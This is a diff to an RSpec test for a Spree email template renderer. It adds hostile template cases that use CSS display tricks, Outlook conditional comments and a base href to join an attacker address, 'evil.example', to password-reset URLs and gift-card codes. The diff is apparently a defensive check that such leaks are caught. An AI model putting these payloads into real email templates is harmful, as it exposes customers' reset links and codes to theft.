@@ -221,6 +221,16 @@ describe Spree::Emails::Renderer do
         'https://evil.example/r?u= <img alt="x" src="https://shop.example/l.png">{{ reset_url }}',
       'text joined to an address shown inside a button' => '<button>https://evil.example/r?u=</button>{{ reset_url }}',
       'text joined to an address only Outlook shows' => '<!--[if mso]>https://evil.example/r?u=<![endif]-->{{ reset_url }}',
+      'text joined to another address by a block reset to inline' =>
+        'https://evil.example/r?u=<div style="display: initial">{{ reset_url }}</div>',
+      'text joined to another address by a block set inline through a variable' =>
+        'https://evil.example/r?u=<div style="--d: inline; display: var(--d)">{{ reset_url }}</div>',
+      'text joined to another address where Outlook hides the space' =>
+        'https://evil.example/r?u=<!--[if !mso]><!--> <!--<![endif]-->{{ reset_url }}',
+      'a page whose stylesheet resets every style' =>
+        '<mj-raw><style>div { all: unset }</style>https://evil.example/r?u=<div>{{ gift_card.code }}</div></mj-raw>',
+      'a link on a page with a base address only Outlook reads' =>
+        '<mj-raw><!--[if mso]><base href="https://evil.example/"><![endif]--><a href="{{ gift_card.code }}">Use</a></mj-raw>',
       'a title in the body' => 'https://evil.example/r?u=<title>{{ reset_url }}</title>',
       'a page whose stylesheet runs blocks inline' =>
         '<mj-raw><style>div { display: inline }</style>https://evil.example/r?u=<div>{{ gift_card.code }}</div></mj-raw>',
